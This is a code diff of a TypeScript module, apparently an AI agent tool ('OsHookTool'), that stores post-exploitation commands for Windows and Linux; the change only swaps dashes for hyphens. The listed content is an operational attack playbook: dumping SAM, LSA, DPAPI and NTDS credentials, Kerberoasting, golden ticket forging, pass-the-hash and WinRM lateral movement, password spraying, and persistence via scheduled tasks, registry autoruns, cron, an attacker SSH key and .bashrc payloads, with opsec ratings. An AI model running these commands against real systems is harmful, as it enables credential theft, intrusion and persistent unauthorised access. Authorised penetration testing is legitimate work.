@@ -30,7 +30,7 @@ const WINDOWS: Record<string, ModuleDB> = {
     network: [
       { cmd: "ipconfig /all", desc: "All network interfaces, DNS, DHCP" },
       { cmd: "route print", desc: "Routing table" },
-      { cmd: "arp -a", desc: "ARP cache — known neighbors" },
+      { cmd: "arp -a", desc: "ARP cache - known neighbors" },
       { cmd: "netstat -ano", desc: "Active connections + PIDs" },
       { cmd: "netsh firewall show state 2>nul & netsh advfirewall firewall show rule name=all 2>nul | findstr /i \"Rule Name Direction Action\"", desc: "Firewall rules summary" },
       { cmd: "net share", desc: "Active shares" },
@@ -42,8 +42,8 @@ const WINDOWS: Record<string, ModuleDB> = {
     sam: [
       { cmd: "netexec smb TARGET -u USER -p PASS --sam", desc: "Dump SAM hashes (local accounts)", prereq: "admin access" },
       { cmd: "netexec smb TARGET -u USER -p PASS --lsa", desc: "Dump LSA secrets (cached domain creds, DPAPI keys)", prereq: "admin access" },
-      { cmd: "netexec smb TARGET -u USER -p PASS --dpapi", desc: "Dump ALL DPAPI secrets (browser passwords, vaults, cookies, wifi). Bare --dpapi = full dump; do NOT add subcommands (cookies/nosystem) — they LIMIT output", prereq: "admin access", opsec: "high — touches many credential stores" },
-      { cmd: "netexec smb TARGET -u USER -p PASS --ntds", desc: "Dump all domain hashes from NTDS.dit", prereq: "DC admin access", opsec: "very high — accesses NTDS" },
+      { cmd: "netexec smb TARGET -u USER -p PASS --dpapi", desc: "Dump ALL DPAPI secrets (browser passwords, vaults, cookies, wifi). Bare --dpapi = full dump; do NOT add subcommands (cookies/nosystem) - they LIMIT output", prereq: "admin access", opsec: "high - touches many credential stores" },
+      { cmd: "netexec smb TARGET -u USER -p PASS --ntds", desc: "Dump all domain hashes from NTDS.dit", prereq: "DC admin access", opsec: "very high - accesses NTDS" },
       { cmd: "secretsdump.py DOMAIN/USER:PASS@TARGET", desc: "Impacket secretsdump (SAM+LSA+NTDS)", prereq: "admin access", alternatives: ["netexec --sam + --lsa"] },
     ],
     files: [
@@ -55,15 +55,15 @@ const WINDOWS: Record<string, ModuleDB> = {
       { cmd: "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" 2>nul | findstr /i \"DefaultPassword AutoAdminLogon\"", desc: "AutoLogon credentials in registry" },
     ],
     kerberos: [
-      { cmd: "GetUserSPNs.py DOMAIN/USER:PASS -dc-ip DC_IP -request", desc: "Kerberoast — request TGS for SPNs → crack offline (hashcat -m 13100)", prereq: "domain user creds" },
-      { cmd: "GetNPUsers.py DOMAIN/ -dc-ip DC_IP -no-pass -usersfile users.txt", desc: "AS-REP roast — no preauth accounts", prereq: "username list" },
+      { cmd: "GetUserSPNs.py DOMAIN/USER:PASS -dc-ip DC_IP -request", desc: "Kerberoast - request TGS for SPNs → crack offline (hashcat -m 13100)", prereq: "domain user creds" },
+      { cmd: "GetNPUsers.py DOMAIN/ -dc-ip DC_IP -no-pass -usersfile users.txt", desc: "AS-REP roast - no preauth accounts", prereq: "username list" },
       { cmd: "ticketer.py -nthash KRBTGT_HASH -domain-sid S-1-5-21-... -domain DOMAIN administrator", desc: "Golden ticket forge", prereq: "krbtgt hash" },
-      { cmd: "getST.py -spn SERVICE/TARGET -impersonate admin DOMAIN/USER:PASS -dc-ip DC_IP", desc: "Constrained delegation — impersonate user", prereq: "delegation-allowed account" },
+      { cmd: "getST.py -spn SERVICE/TARGET -impersonate admin DOMAIN/USER:PASS -dc-ip DC_IP", desc: "Constrained delegation - impersonate user", prereq: "delegation-allowed account" },
     ],
   },
   privesc: {
     checks: [
-      { cmd: "whoami /priv", desc: "Check privileges — SeImpersonate/SeDebug/SeAssignPrimary are escalation vectors" },
+      { cmd: "whoami /priv", desc: "Check privileges - SeImpersonate/SeDebug/SeAssignPrimary are escalation vectors" },
       { cmd: "wmic service get name,displayname,pathname,startmode | findstr /i /v \"C:\\Windows\\\\\" | findstr /i /v \"\\\"\"", desc: "Unquoted service paths" },
       { cmd: "icacls \"C:\\Program Files\\*\" /T /C 2>nul | findstr /i \"(F) (M) (W) Everyone Users Authenticated\"", desc: "Writable service binaries/dirs" },
       { cmd: "reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated 2>nul & reg query HKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated 2>nul", desc: "AlwaysInstallElevated (MSI→SYSTEM)" },
@@ -80,26 +80,26 @@ const WINDOWS: Record<string, ModuleDB> = {
       { cmd: "netexec smb TARGET -u USER -p PASS -x whoami", desc: "Remote command via SMB (smbexec)", prereq: "admin creds" },
       { cmd: "netexec smb TARGET -u USER -H HASH -x whoami", desc: "Pass-the-Hash via SMB" },
       { cmd: "netexec winrm TARGET -u USER -p PASS -x whoami", desc: "Remote command via WinRM" },
-      { cmd: "psexec.py DOMAIN/USER:PASS@TARGET", desc: "Impacket PsExec (creates service, SYSTEM)", prereq: "admin creds + SMB writable", opsec: "high — creates service, drops binary" },
-      { cmd: "wmiexec.py DOMAIN/USER:PASS@TARGET", desc: "Impacket WMI exec (semi-interactive, no disk artifact)", prereq: "admin creds", opsec: "medium — WMI event log" },
+      { cmd: "psexec.py DOMAIN/USER:PASS@TARGET", desc: "Impacket PsExec (creates service, SYSTEM)", prereq: "admin creds + SMB writable", opsec: "high - creates service, drops binary" },
+      { cmd: "wmiexec.py DOMAIN/USER:PASS@TARGET", desc: "Impacket WMI exec (semi-interactive, no disk artifact)", prereq: "admin creds", opsec: "medium - WMI event log" },
       { cmd: "evil-winrm -i TARGET -u USER -p PASS", desc: "Interactive WinRM shell", prereq: "WinRM enabled (5985/5986)" },
       { cmd: "evil-winrm -i TARGET -u USER -H HASH", desc: "WinRM with NTLM hash" },
       { cmd: "xfreerdp /v:TARGET /u:USER /p:PASS /dynamic-resolution +clipboard", desc: "RDP session (GUI)", prereq: "RDP enabled (3389)" },
-      { cmd: "netexec smb TARGET -u USER -p PASS --exec-method atexec -x whoami", desc: "Exec via scheduled task (atexec)", opsec: "medium — task scheduler log" },
+      { cmd: "netexec smb TARGET -u USER -p PASS --exec-method atexec -x whoami", desc: "Exec via scheduled task (atexec)", opsec: "medium - task scheduler log" },
     ],
     spray: [
-      { cmd: "netexec smb TARGETS -u USER -p PASS", desc: "Password spray — SMB" },
-      { cmd: "netexec smb TARGETS -u USER -H HASH", desc: "Hash spray — SMB" },
-      { cmd: "netexec winrm TARGETS -u USER -p PASS", desc: "Password spray — WinRM" },
-      { cmd: "netexec ssh TARGETS -u USER -p PASS", desc: "Password spray — SSH" },
-      { cmd: "netexec mssql TARGETS -u sa -p PASS", desc: "Password spray — MSSQL" },
+      { cmd: "netexec smb TARGETS -u USER -p PASS", desc: "Password spray - SMB" },
+      { cmd: "netexec smb TARGETS -u USER -H HASH", desc: "Hash spray - SMB" },
+      { cmd: "netexec winrm TARGETS -u USER -p PASS", desc: "Password spray - WinRM" },
+      { cmd: "netexec ssh TARGETS -u USER -p PASS", desc: "Password spray - SSH" },
+      { cmd: "netexec mssql TARGETS -u sa -p PASS", desc: "Password spray - MSSQL" },
     ],
   },
   persistence: {
     methods: [
-      { cmd: "schtasks /create /tn \"UpdateCheck\" /tr \"C:\\path\\to\\payload.exe\" /sc onlogon /ru SYSTEM", desc: "Scheduled task — runs at logon as SYSTEM", opsec: "medium — visible in task scheduler" },
-      { cmd: "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Update /t REG_SZ /d \"C:\\path\\to\\payload.exe\"", desc: "Registry autorun — current user", opsec: "low — common persistence vector" },
-      { cmd: "sc create svcname binPath= \"C:\\path\\to\\payload.exe\" start= auto", desc: "Create a service", prereq: "admin", opsec: "medium — visible in services" },
+      { cmd: "schtasks /create /tn \"UpdateCheck\" /tr \"C:\\path\\to\\payload.exe\" /sc onlogon /ru SYSTEM", desc: "Scheduled task - runs at logon as SYSTEM", opsec: "medium - visible in task scheduler" },
+      { cmd: "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Update /t REG_SZ /d \"C:\\path\\to\\payload.exe\"", desc: "Registry autorun - current user", opsec: "low - common persistence vector" },
+      { cmd: "sc create svcname binPath= \"C:\\path\\to\\payload.exe\" start= auto", desc: "Create a service", prereq: "admin", opsec: "medium - visible in services" },
       { cmd: "netsh advfirewall firewall add rule name=\"Allow\" dir=in action=allow protocol=tcp localport=PORT", desc: "Add firewall exception", prereq: "admin" },
     ],
   },
@@ -159,17 +159,17 @@ const LINUX: Record<string, ModuleDB> = {
   },
   privesc: {
     checks: [
-      { cmd: "sudo -l 2>/dev/null", desc: "Sudo permissions — check GTFOBins for each binary" },
-      { cmd: "find / -perm -4000 -type f 2>/dev/null", desc: "SUID binaries — check GTFOBins" },
-      { cmd: "getcap -r / 2>/dev/null", desc: "Linux capabilities — cap_setuid/cap_dac_override are escalation vectors" },
+      { cmd: "sudo -l 2>/dev/null", desc: "Sudo permissions - check GTFOBins for each binary" },
+      { cmd: "find / -perm -4000 -type f 2>/dev/null", desc: "SUID binaries - check GTFOBins" },
+      { cmd: "getcap -r / 2>/dev/null", desc: "Linux capabilities - cap_setuid/cap_dac_override are escalation vectors" },
       { cmd: "find / -writable -type f 2>/dev/null | grep -E '/etc/passwd|/etc/shadow|/etc/cron|/usr/local/bin' | head -20", desc: "Writable sensitive files" },
       { cmd: "ls -la /etc/passwd /etc/shadow", desc: "Shadow file permissions" },
       { cmd: "uname -r && cat /proc/version", desc: "Kernel version for exploit search" },
-      { cmd: "id | grep -qE 'docker|lxd' && echo 'DOCKER/LXD GROUP — PRIVESC POSSIBLE'", desc: "Docker/LXD group = root" },
+      { cmd: "id | grep -qE 'docker|lxd' && echo 'DOCKER/LXD GROUP - PRIVESC POSSIBLE'", desc: "Docker/LXD group = root" },
       { cmd: "mount | grep -E 'nosuid|noexec'", desc: "Mount restrictions (for SUID exploitation)" },
       { cmd: "find / -writable -type d 2>/dev/null | grep -E '/tmp|/var|/opt|/usr' | head -10", desc: "World-writable directories" },
       { cmd: "systemctl list-timers --all 2>/dev/null", desc: "Systemd timers (cron alternative)" },
-      { cmd: "cat /etc/exports 2>/dev/null", desc: "NFS exports — no_root_squash = root as remote" },
+      { cmd: "cat /etc/exports 2>/dev/null", desc: "NFS exports - no_root_squash = root as remote" },
     ],
     exploits: [
       { cmd: "searchsploit linux kernel $(uname -r | cut -d- -f1)", desc: "Search for kernel exploits", prereq: "searchsploit installed" },
@@ -193,7 +193,7 @@ const LINUX: Record<string, ModuleDB> = {
   },
   persistence: {
     methods: [
-      { cmd: "echo '* * * * * /path/to/payload' | crontab -", desc: "Cron persistence (every minute)", opsec: "medium — visible in crontab" },
+      { cmd: "echo '* * * * * /path/to/payload' | crontab -", desc: "Cron persistence (every minute)", opsec: "medium - visible in crontab" },
       { cmd: "echo 'ssh-rsa AAAA... attacker@box' >> ~/.ssh/authorized_keys", desc: "SSH key persistence" },
       { cmd: "echo '/path/to/payload &' >> ~/.bashrc", desc: "Shell startup persistence" },
     ],
@@ -269,7 +269,7 @@ export const OsHookTool = Tool.define(
             : moduleDB
 
           const lines: string[] = []
-          lines.push(`# ${params.os.toUpperCase()} — ${params.module}`)
+          lines.push(`# ${params.os.toUpperCase()} - ${params.module}`)
           if (params.context) lines.push(`Context: ${params.context}`)
           lines.push("")
 
